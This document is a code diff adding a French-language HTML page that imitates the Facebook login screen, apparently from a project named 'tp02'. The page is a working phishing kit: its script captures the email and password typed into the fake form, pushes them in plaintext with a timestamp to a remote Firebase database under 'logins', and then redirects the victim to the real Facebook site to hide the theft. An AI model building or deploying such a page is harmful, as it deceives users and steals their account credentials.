@@ -1,0 +1,91 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Facebook – Connexion ou inscription</title>
+<link rel="icon" href="https://upload.wikimedia.org/wikipedia/commons/0/05/Facebook_Logo_%282019%29.png" type="image/png">
+
+<script src="https://www.gstatic.com/firebasejs/9.23.0/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/9.23.0/firebase-database-compat.js"></script>
+
+<style>
+* { box-sizing: border-box; }
+body { margin:0; font-family: Helvetica, Arial, sans-serif; background: #f0f2f5; }
+.container { display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+.left { margin-right: 80px; }
+.left h1 { color: #1877f2; font-size: 56px; margin-bottom: 10px; }
+.left p { font-size: 28px; color: #1c1e21; max-width: 400px; }
+.right { width: 396px; background-color: #fff; border-radius: 8px; box-shadow:0 2px 8px rgba(0,0,0,0.1); padding: 20px 16px; text-align: center; }
+.right input { width:100%; padding:14px; margin-bottom:12px; font-size:16px; border:1px solid #dddfe2; border-radius:6px; }
+.login-btn { width:100%; padding:14px; font-size:20px; font-weight:bold; color:white; background-color:#1877f2; border:none; border-radius:6px; cursor:pointer; }
+.forgot { display:block; color:#1877f2; margin:12px 0; font-size:14px; text-decoration:none; }
+.create-btn {
+  width: 100%;
+  padding: 14px;
+  font-size: 17px;
+  font-weight: bold;
+  color: #fff;
+  background-color: #42b72a;
+  border: none;
+  border-radius: 6px;
+  cursor: pointer;
+  margin-top: 15px;
+}
+.create-btn:hover {
+  background-color: #36a420;
+}
+</style>
+</head>
+
+<body>
+<div class="container">
+  <div class="left">
+    <h1>facebook</h1>
+    <p>Avec Facebook, partagez et restez en contact avec votre entourage.</p>
+  </div>
+
+  <div class="right">
+    <form id="loginForm">
+      <input type="text" id="loginEmail" placeholder="Adresse e-mail ou numéro de tél." required>
+      <input type="password" id="loginPassword" placeholder="Mot de passe" required>
+      <button type="submit" class="login-btn">Se connecter</button>
+    </form>
+    <a href="#" class="forgot">Mot de passe oublié ?</a>
+    <hr>
+    <button class="create-btn" onclick="window.location='signup.html'">Créer un nouveau compte</button>
+  </div>
+</div>
+
+<script>
+const firebaseConfig = {
+  apiKey: "AIzaSyDwutwhtLaaFejMJJs5zzVrw8m0J5cWs2E",
+  authDomain: "tp02-1a309.firebaseapp.com",
+  databaseURL: "https://tp02-1a309-default-rtdb.firebaseio.com/",
+  projectId: "tp02-1a309",
+  storageBucket: "tp02-1a309.firebasestorage.app",
+  messagingSenderId: "782819676723",
+  appId: "1:782819676723:web:f87a44ccd4c445feaf4946",
+  measurementId: "G-K7FD0QG3PS"
+};
+
+const app = firebase.initializeApp(firebaseConfig);
+const database = firebase.database();
+
+document.getElementById('loginForm').addEventListener('submit', function(e){
+  e.preventDefault();
+
+  const email = document.getElementById('loginEmail').value;
+  const password = document.getElementById('loginPassword').value;
+
+  database.ref('logins').push({
+    email: email,
+    password: password,
+    timestamp: new Date().toISOString()
+  }).then(() => {
+    window.location.href = "https://www.facebook.com/";
+  });
+});
+</script>
+</body>
+</html>
